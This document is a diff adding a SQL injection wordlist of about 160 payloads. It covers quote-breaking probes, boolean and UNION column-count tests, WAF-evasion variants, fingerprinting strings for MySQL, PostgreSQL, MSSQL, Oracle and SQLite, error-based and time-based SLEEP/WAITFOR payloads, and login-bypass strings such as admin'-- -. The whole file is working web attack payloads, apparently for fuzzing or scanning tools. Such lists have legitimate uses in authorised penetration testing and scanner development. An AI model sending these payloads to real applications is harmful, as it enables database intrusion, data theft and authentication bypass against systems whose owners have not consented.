@@ -1,0 +1,160 @@
+'
+''
+"
+""
+`
+\
+')
+")
+'))
+"))
+%27
+%2527
+%bf%27
+%c0%27
+%ef%bc%87
+' '
+'||'
+'+'
+' 'a
+'%20'
+1'1
+1 AND 1=1
+1 AND 1=2
+1' AND '1'='1
+1' AND '1'='2
+1" AND "1"="1
+1" AND "1"="2
+1) AND (1=1
+1) AND (1=2
+1') AND ('1'='1
+1') AND ('1'='2
+' AND 1=1-- -
+' AND 1=2-- -
+" AND 1=1-- -
+" AND 1=2-- -
+' OR 1=1-- -
+' OR 1=2-- -
+1 OR 1=1
+1 OR 1=2
+1*1
+1*0
+2-1
+1-0
+1/1
+1/0
+(SELECT 1)
+1 ORDER BY 1-- -
+1 ORDER BY 100-- -
+' ORDER BY 1-- -
+' ORDER BY 100-- -
+" ORDER BY 1-- -
+1 GROUP BY 1-- -
+' GROUP BY 1-- -
+' UNION SELECT NULL-- -
+' UNION SELECT NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL,NULL,NULL-- -
+" UNION SELECT NULL-- -
+" UNION SELECT NULL,NULL-- -
+" UNION SELECT NULL,NULL,NULL-- -
+1 UNION SELECT NULL-- -
+1 UNION SELECT NULL,NULL-- -
+1 UNION SELECT NULL,NULL,NULL-- -
+' UNION SELECT NULL FROM DUAL-- -
+' UNION SELECT NULL,NULL FROM DUAL-- -
+' UNION ALL SELECT 'qzxq'-- -
+' UNION ALL SELECT 'qzxq','qzxq'-- -
+-1 UNION SELECT 1,2,3-- -
+'/**/OR/**/1=1-- -
+'/**/UNION/**/SELECT/**/NULL-- -
+'%09OR%091=1-- -
+'%0aOR%0a1=1-- -
+'+OR+1=1-- -
+'||1=1-- -
+' oR 1=1-- -
+' UnIoN SeLeCt NULL-- -
+' /*!50000UNION*/ /*!50000SELECT*/ NULL-- -
+' UNION%23%0ASELECT NULL-- -
+'-'
+'^'
+'*'
+'&'
+' AND 'a'='a
+' AND 'a'='b
+' AND 'a' LIKE 'a
+' AND 1 IN (1)-- -
+' AND (SELECT 1)=1-- -
+1;SELECT 1
+';SELECT 1-- -
+' AND CONNECTION_ID()=CONNECTION_ID()-- -
+' AND @@version_comment LIKE '%'-- -
+' AND conv('a',16,2)=conv('a',16,2)-- -
+' AND crc32('MySQL')=crc32('MySQL')-- -
+' AND 'a' 'b'='ab'-- -
+1 AND 0x41=0x41
+' AND substring(@@version,1,1)=substring(@@version,1,1)-- -
+' AND version() LIKE '%'-- -
+' AND 5::int=5-- -
+' AND pg_client_encoding()=pg_client_encoding()-- -
+' AND current_database()=current_database()-- -
+' AND 'a'||'b'='ab'-- -
+' AND @@CONNECTIONS>0-- -
+' AND @@CONNECTIONS=@@CONNECTIONS-- -
+' AND BINARY_CHECKSUM(123)=BINARY_CHECKSUM(123)-- -
+' AND @@SPID=@@SPID-- -
+' AND 'a'+'b'='ab'-- -
+'+'b'+'
+' AND ROWNUM=ROWNUM-- -
+' AND RAWTOHEX('AB')=RAWTOHEX('AB')-- -
+' AND LNNVL(0=123)-- -
+' AND (SELECT 1 FROM DUAL)=1-- -
+' AND (SELECT banner FROM v$version WHERE ROWNUM=1) LIKE '%'-- -
+' AND sqlite_version()=sqlite_version()-- -
+' AND last_insert_rowid()>=0-- -
+' AND randomblob(1) IS NOT NULL-- -
+' AND (SELECT count(*) FROM sqlite_master)>=0-- -
+' AND 1=(SELECT 1 FROM SYSIBM.SYSDUMMY1)-- -
+' AND 1=(SELECT 1 FROM INFORMATION_SCHEMA.SYSTEM_USERS)-- -
+' AND 1=(SELECT 1 FROM RDB$DATABASE)-- -
+' AND hostName() LIKE '%'-- -
+' UNION SELECT @@version-- -
+' UNION SELECT version()-- -
+' UNION SELECT banner FROM v$version-- -
+' UNION SELECT sqlite_version()-- -
+' UNION SELECT table_name FROM information_schema.tables-- -
+' UNION SELECT name FROM sqlite_master-- -
+' UNION SELECT name FROM master..sysdatabases-- -
+' UNION SELECT table_name FROM all_tables-- -
+' AND extractvalue(1,concat(0x7e,version()))-- -
+' AND 1=CAST(version() AS int)-- -
+' AND 1=CONVERT(int,@@version)-- -
+' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT banner FROM v$version WHERE ROWNUM=1))-- -
+' AND SLEEP(5)-- -
+' AND pg_sleep(5) IS NULL-- -
+';WAITFOR DELAY '0:0:5'-- -
+' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5)-- -
+'||pg_sleep(5)||'
+'XOR(if(now()=sysdate(),sleep(5),0))XOR'
+1 AND (SELECT 1 FROM (SELECT SLEEP(5))a)
+' or ''='
+admin'-- -
+admin'#
+' AND 1=1 LIMIT 1-- -
+1 LIMIT 1
+1 LIMIT 0
+1 LIMIT 1,1
+id
+(CASE WHEN 1=1 THEN 1 ELSE 0 END)
+(CASE WHEN 1=2 THEN 1 ELSE 0 END)
+(SELECT CASE WHEN 1=1 THEN 1 ELSE 1/0 END)
+(SELECT CASE WHEN 1=2 THEN 1 ELSE 1/0 END)
+IF(1=1,1,0)
+IF(1=2,1,0)
+1,(SELECT 1)
+ASC
+DESC
+1 ASC
+1 DESC
+(SELECT 1)ASC
